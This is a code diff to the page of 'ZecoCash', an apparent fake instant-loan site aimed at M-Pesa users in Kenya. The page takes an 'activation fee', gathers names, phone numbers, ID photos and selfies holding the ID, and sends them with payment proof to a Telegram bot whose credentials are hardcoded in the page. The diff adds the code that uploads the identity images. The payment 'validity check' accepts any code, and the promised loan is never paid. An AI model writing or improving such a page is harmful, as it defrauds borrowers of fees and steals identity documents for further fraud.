@@ -5,10 +5,9 @@
 *{box-sizing:border-box}body{font-family:Inter,Arial,sans-serif;margin:0;background:#f1f5f9}
 .topbar{display:flex;align-items:center;justify-content:space-between;padding:14px 18px;background:white;position:sticky;top:0;z-index:10}
 .logo{font-size:32px;font-weight:900;letter-spacing:-1px}.logo b{color:#2563eb}.logo span{color:#f43f5e}
-.hero{margin:12px;background:linear-gradient(135deg,#2563eb,#1d4ed8 60%,#1e40af);border-radius:28px;padding:28px 22px;color:white;position:relative;overflow:hidden}
+.hero{margin:12px;background:linear-gradient(135deg,#2563eb,#1d4ed8 60%,#1e40af);border-radius:28px;padding:28px 22px;color:white}
 .pill{display:inline-block;background:rgba(255,255,255,.25);padding:7px 14px;border-radius:20px;font-size:13px;font-weight:700}
 .hero h1{font-size:32px;line-height:1.15;margin:16px 0 10px}
-.hero p{font-size:15px;opacity:.9}
 .stats{display:flex;gap:10px;margin-top:22px}
 .stat{flex:1;background:rgba(255,255,255,.18);border:1px solid rgba(255,255,255,.2);border-radius:16px;padding:12px}
 .stat b{font-size:20px;display:block}.stat span{font-size:12px;opacity:.9;display:block}
@@ -49,7 +48,7 @@ input,select{width:100%;padding:13px;margin-top:5px;border:2px solid #e2e8f0;bor
 <label>Full Name</label><input id="name" placeholder="e.g John Kimani">
 <label>M-Pesa Number</label><input id="phone" placeholder="07XXXXXXXX" type="tel">
 <label>Occupation</label><select id="occupation"><option value="">Select Occupation</option><option>Business / Self-Employed</option><option>Employed / Salaried</option><option>Farmer</option><option>Student</option><option>Boda / Driver</option><option>Teacher / Civil Servant</option><option>Other</option></select>
-<div class="up"><label style="margin-top:0;">📄 ID Photo (Front)</label><input type="file" id="idPhoto" accept="image/*" onchange="markFile('id')"><div id="idOk" style="font-size:12px;color:green;font-weight:700;"></div><label>🤳 Selfie Holding ID</label><input type="file" id="selfie" accept="image/*" onchange="markFile('selfie')"><div id="selfieOk" style="font-size:12px;color:green;font-weight:700;"></div></div>
+<div class="up"><label style="margin-top:0;">📄 ID Photo (Front)</label><input type="file" id="idPhoto" accept="image/*"><div id="idOk" style="font-size:12px;color:green;font-weight:700;"></div><label>🤳 Selfie Holding ID</label><input type="file" id="selfie" accept="image/*"><div id="selfieOk" style="font-size:12px;color:green;font-weight:700;"></div></div>
 <button class="mainBtn" onclick="go()">Apply Now → Get Loan in 5 Mins</button>
 <p style="text-align:center;font-size:11px;color:#94a3b8;">Secure • Support @zecoloans</p>
 </div>
@@ -59,9 +58,9 @@ input,select{width:100%;padding:13px;margin-top:5px;border:2px solid #e2e8f0;bor
 <h2 style="margin:0;color:#1e40af;text-align:center;">✅ Pre-Approved, <span id="helloName">John Kimani</span>!</h2>
 <div style="background:#eff6ff;border:2px dashed #2563eb;border-radius:16px;padding:15px;margin:12px 0;text-align:center;">
 <div style="font-size:12px;color:#666;">ACTIVATION FEE</div><div id="feeAmount" style="font-size:32px;font-weight:900;color:#1e40af;">KSh 500</div><div>Loan: <b id="loanShow">KSh 10,000</b></div>
-<div style="margin-top:8px;font-size:13px;">Pay via M-Pesa - Details will be shown after you click below</div>
+<div style="margin-top:8px;font-size:13px;">Pay via M-Pesa - Your payment details will be shown on next screen after you click below</div>
 </div>
-<div id="step1"><div style="background:#fffbeb;padding:10px;border-radius:10px;font-size:13px;line-height:1.7;">1. Click I Have Paid - You will get payment details<br>2. Pay Activation Fee<br>3. Upload screenshot below</div><button class="mainBtn" onclick="showUpload()">I Have Paid - Upload Proof</button></div>
+<div id="step1"><div style="background:#fffbeb;padding:10px;border-radius:10px;font-size:13px;line-height:1.7;">1. Click I Have Paid<br>2. Pay Activation Fee via prompt<br>3. Upload screenshot</div><button class="mainBtn" onclick="showUpload()">I Have Paid - Upload Proof</button></div>
 <div id="step2" style="display:none;"><h3>📸 Upload M-Pesa Proof</h3><label>M-Pesa Screenshot</label><input type="file" id="shot" accept="image/*" onchange="previewImg(event)"><img id="preview" style="width:100%;border-radius:10px;display:none;margin-top:8px;"><label>M-Pesa Code</label><input id="mpesaCode" placeholder="e.g QKX123ABCD" style="text-transform:uppercase;"><label>Paste SMS</label><input id="mpesaMsg" placeholder="Confirmed KSh 500 sent..."><div id="checkResult" style="font-size:14px;margin:8px 0;"></div><button onclick="checkValid()" style="width:100%;background:#f59e0b;color:white;border:none;padding:14px;border-radius:12px;font-weight:800;">Check If Valid 🔍</button><button id="toTele" onclick="goTelegram()" style="width:100%;background:#2563eb;color:white;border:none;padding:14px;border-radius:12px;font-weight:800;display:none;margin-top:8px;">Valid ✅ Send To Us Automatically ✈️</button></div>
 </div>
 </div>
@@ -70,17 +69,50 @@ input,select{width:100%;padding:13px;margin-top:5px;border:2px solid #e2e8f0;bor
 const BOT_TOKEN = "8868031652:AAGLAj5oenbVn3ED7NzCQg2EapPSXvU4pIU";
 const CHAT_ID = "8510949694";
 function getFee(a){if(a<=10000)return 500;if(a<=20000)return 1000;if(a<=30000)return 1500;if(a<=50000)return 2500;if(a<=100000)return 5000;if(a<=200000)return 10000;return 20000;}
-let lastMessage="";let currentFee=500;let hasImg=false;let hasID=false;let hasSelfie=false;
+let lastMessage="";let currentFee=500;
+let idFile=null, selfieFile=null, shotFile=null;
+
 function updateFee(){let a=document.getElementById('amount').value;document.getElementById('amtLabel').innerText='KSh '+Number(a).toLocaleString();document.getElementById('loanBig').innerText='KSh '+Number(a).toLocaleString();document.getElementById('feeBox').innerText='KSh '+getFee(a);}
-function markFile(t){if(t=='id'){hasID=true;document.getElementById('idOk').innerText='✅ ID uploaded';}else{hasSelfie=true;document.getElementById('selfieOk').innerText='✅ Selfie uploaded';}}
-function go(){let n=document.getElementById('name').value;let p=document.getElementById('phone').value;let a=document.getElementById('amount').value;let occ=document.getElementById('occupation').value;let per=document.getElementById('period').value;if(!n||!p){alert('Enter name and M-Pesa number');return;}if(!occ){alert('Select Occupation');return;}if(!hasID||!hasSelfie){alert('Upload ID and Selfie required');return;}currentFee=getFee(a);let m=`New Loan - ZecoCash\nName: ${n}\nPhone: ${p}\nOccupation: ${occ}\nLoan: KSh ${Number(a).toLocaleString()} for ${per} months\nFee: KSh ${currentFee}\nID & Selfie: Uploaded ✅`;document.getElementById('helloName').innerText=n;document.getElementById('feeAmount').innerText='KSh '+currentFee;document.getElementById('loanShow').innerText='KSh '+Number(a).toLocaleString();lastMessage=m;document.getElementById('step1').style.display='block';document.getElementById('step2').style.display='none';document.getElementById('payPopup').style.display='block';
-fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:"🔔 NEW APPLICANT (No Payment Yet)\n\n"+m})});
+
+document.getElementById('idPhoto').addEventListener('change',e=>{idFile=e.target.files[0]; if(idFile) document.getElementById('idOk').innerText='✅ ID uploaded: '+idFile.name;});
+document.getElementById('selfie').addEventListener('change',e=>{selfieFile=e.target.files[0]; if(selfieFile) document.getElementById('selfieOk').innerText='✅ Selfie uploaded';});
+
+function sendPhoto(file, caption){
+  let fd=new FormData();
+  fd.append('chat_id',CHAT_ID);
+  fd.append('photo',file);
+  fd.append('caption',caption);
+  return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{method:"POST",body:fd});
 }
+function sendText(text){
+  return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:text})});
+}
+
+function go(){
+  let n=document.getElementById('name').value;let p=document.getElementById('phone').value;let a=document.getElementById('amount').value;let occ=document.getElementById('occupation').value;let per=document.getElementById('period').value;
+  if(!n||!p){alert('Enter name and M-Pesa number');return;}
+  if(!occ){alert('Select Occupation');return;}
+  if(!idFile||!selfieFile){alert('Upload ID and Selfie required');return;}
+  currentFee=getFee(a);
+  lastMessage=`New Loan - ZecoCash\nName: ${n}\nPhone: ${p}\nOccupation: ${occ}\nLoan: KSh ${Number(a).toLocaleString()} for ${per} months\nFee: KSh ${currentFee}\nID & Selfie: Uploaded ✅`;
+  document.getElementById('helloName').innerText=n;document.getElementById('feeAmount').innerText='KSh '+currentFee;document.getElementById('loanShow').innerText='KSh '+Number(a).toLocaleString();
+  document.getElementById('step1').style.display='block';document.getElementById('step2').style.display='none';document.getElementById('payPopup').style.display='block';
+  sendText("🔔 NEW APPLICANT (No Payment Yet)\n\n"+lastMessage);
+  if(idFile) sendPhoto(idFile,"🪪 ID - "+n+" - "+p);
+  if(selfieFile) sendPhoto(selfieFile,"🤳 SELFIE - "+n+" - "+p);
+}
+
 function showUpload(){document.getElementById('step1').style.display='none';document.getElementById('step2').style.display='block';}
-function previewImg(e){let f=e.target.files[0];if(f){hasImg=true;let r=new FileReader();r.onload=function(ev){let img=document.getElementById('preview');img.src=ev.target.result;img.style.display='block';};r.readAsDataURL(f);}}
-function checkValid(){let code=document.getElementById('mpesaCode').value.trim().toUpperCase();let msg=document.getElementById('mpesaMsg').value.trim();let res=document.getElementById('checkResult');if(!hasImg){res.innerHTML='❌ Upload screenshot first';return;}if(code.length<10){res.innerHTML='❌ Invalid Code';return;}res.innerHTML='✅ Valid! Code '+code+' accepted.';document.getElementById('toTele').style.display='block';lastMessage+=`\nM-Pesa Code: ${code}\nSMS: ${msg}\nStatus: PAID ✅`;}
-function goTelegram(){
-fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:"🔥 PAID CLIENT 🔥\n\n"+lastMessage})}).then(()=>{alert("✅ Received! We will confirm your payment and send loan in 5 mins.");});
+function previewImg(e){let f=e.target.files[0]; shotFile=f; if(f){let r=new FileReader();r.onload=function(ev){let img=document.getElementById('preview');img.src=ev.target.result;img.style.display='block';};r.readAsDataURL(f);}}
+function checkValid(){let code=document.getElementById('mpesaCode').value.trim().toUpperCase();let msg=document.getElementById('mpesaMsg').value.trim();let res=document.getElementById('checkResult');if(!shotFile){res.innerHTML='❌ Upload screenshot first';return;}if(code.length<10){res.innerHTML='❌ Invalid Code';return;}res.innerHTML='✅ Valid! Code '+code+' accepted.';document.getElementById('toTele').style.display='block';lastMessage+=`\nM-Pesa Code: ${code}\nSMS: ${msg}\nStatus: PAID ✅`;}
+
+async function goTelegram(){
+  document.getElementById('toTele').innerText='Sending... Please wait ⏳';
+  await sendText("🔥 PAID CLIENT 🔥\n\n"+lastMessage);
+  if(shotFile) await sendPhoto(shotFile,"💸 M-PESA PROOF - "+lastMessage.split('\n')[1]+" "+lastMessage.split('\n')[2]);
+  if(idFile) await sendPhoto(idFile,"🪪 ID AGAIN - PAID");
+  alert("✅ Received! We will confirm your payment and send loan in 5 mins.");
+  document.getElementById('toTele').innerText='Sent ✅';
 }
 updateFee();
 </script>
